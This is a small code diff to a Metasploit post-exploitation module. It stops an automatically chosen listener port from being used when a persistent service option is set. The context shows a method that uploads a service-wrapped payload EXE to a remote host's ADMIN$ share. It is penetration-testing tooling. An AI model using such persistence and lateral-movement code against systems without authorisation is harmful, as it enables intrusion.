@@ -113,6 +113,12 @@ class MetasploitModule < Msf::Post
 
   private
 
+  # A retained service (SERVICE_PERSIST) runs an EXE that has the port written into it. A port chosen at run time
+  # belongs to a temporary handler that is stopped when this module ends, so it must not be used in that case.
+  def automatic_lport?
+    super && !datastore['SERVICE_PERSIST']
+  end
+
   # Generates the service-wrapped EXE and writes it to \\target\ADMIN$\<filename>.
   def upload_payload_exe(simple, target_host, lhost)
     payload_data = generate_upgrade_payload(lhost, datastore['LPORT'], datastore['PAYLOAD'])
